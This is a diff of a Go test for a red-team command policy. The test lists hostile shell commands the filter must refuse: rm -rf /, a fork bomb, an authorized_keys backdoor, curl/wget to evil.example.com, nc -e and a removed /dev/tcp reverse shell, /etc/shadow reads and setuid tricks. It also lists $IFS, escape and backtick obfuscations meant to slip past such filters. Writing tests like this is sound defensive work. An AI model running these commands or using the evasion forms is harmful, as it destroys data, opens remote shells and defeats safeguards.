@@ -145,21 +145,50 @@ func TestRedteamPromptBlocks(t *testing.T) {
 	}
 }
 
-// The command policy refuses destructive, persistence, outbound and mass
-// collection commands before anything is sent, and allows plain reconnaissance.
+// The command policy decides on tokens, not on substrings: the escape, $IFS and
+// flag-splitting forms of the same command are refused identically.
 func TestRedteamCommandPolicy(t *testing.T) {
 	for _, tc := range []struct {
 		command  string
 		category string
 	}{
+		// Literal forms.
 		{"rm -rf /", "destructive"},
 		{"dd if=/dev/zero of=/dev/sda", "destructive"},
 		{"crontab -l", "persistence"},
 		{"echo x >> ~/.ssh/authorized_keys", "persistence"},
 		{"curl http://evil.example.com/x", "outbound"},
-		{"bash -i >& /dev/tcp/1.2.3.4/4444 0>&1", "outbound"},
+		{"wget http://evil.example.com/x", "outbound"},
+		{"nc -e /bin/sh 1.2.3.4 4444", "outbound"},
 		{"find / -name id_rsa", "mass_collection"},
 		{"cat /etc/shadow", "mass_collection"},
+		{":(){ :|:& };:", "destructive"},
+		// The same commands through an escape, $IFS or a split flag.
+		{`r\m -rf /`, "destructive"},
+		{"rm${IFS}-rf${IFS}/", "destructive"},
+		{"rm$IFS-rf$IFS/", "destructive"},
+		{"rm -r -f /", "destructive"},
+		{`rm -rf "/"`, "destructive"},
+		{"cron`tab` -l", "persistence"},
+		{"cu`rl` http://evil.example.com/x", "outbound"},
+		// Prefixes that hide the real program.
+		{"sudo -i", "privilege_escalation"},
+		{"su -", "privilege_escalation"},
+		{"doas id", "privilege_escalation"},
+		{"sh -c 'rm -rf /'", "destructive"},
+		{"bash -c 'curl http://evil.example.com/x'", "outbound"},
+		{"env FOO=bar rm -rf /", "destructive"},
+		{"nohup rm -rf /", "destructive"},
+		// Privilege escalation shapes.
+		{"chmod u+s /bin/sh", "privilege_escalation"},
+		{"chmod 4755 /bin/sh", "privilege_escalation"},
+		{"chown root /tmp/x", "privilege_escalation"},
+		{"setcap cap_setuid+ep /tmp/x", "privilege_escalation"},
+		// Egress helpers that are not in the plain list.
+		{"python3 -m http.server", "outbound"},
+		{"openssl s_client -connect 1.2.3.4:443", "outbound"},
+		// Shape checks.
+		{"bash -i", "outbound"},
 		{"   ", "empty"},
 		{strings.Repeat("a", 1100), "too_long"},
 	} {
@@ -171,7 +200,12 @@ func TestRedteamCommandPolicy(t *testing.T) {
 			t.Errorf("%q: no reason", tc.command)
 		}
 	}
-	for _, command := range []string{"id", "whoami", "hostname", "uname -a", "pwd", "ls -la", "ps aux", "cat /etc/hostname", "ip addr"} {
+	for _, command := range []string{
+		"id", "whoami", "hostname", "uname -a", "pwd", "ls -la", "ps aux",
+		"cat /etc/hostname", "ip addr", "rm /tmp/x", "rm -rf /tmp/pentest",
+		"chmod 644 /tmp/x", "find /tmp -name id_rsa", "tar -xzf /tmp/a.tar.gz",
+		"cat /etc/passwd", "df -h", "netstat -an", "sed -n 1,5p /etc/hostname",
+	} {
 		if category, reason := redteamCommandRefusal(command); category != "" {
 			t.Errorf("%q was refused as %s: %s", command, category, reason)
 		}
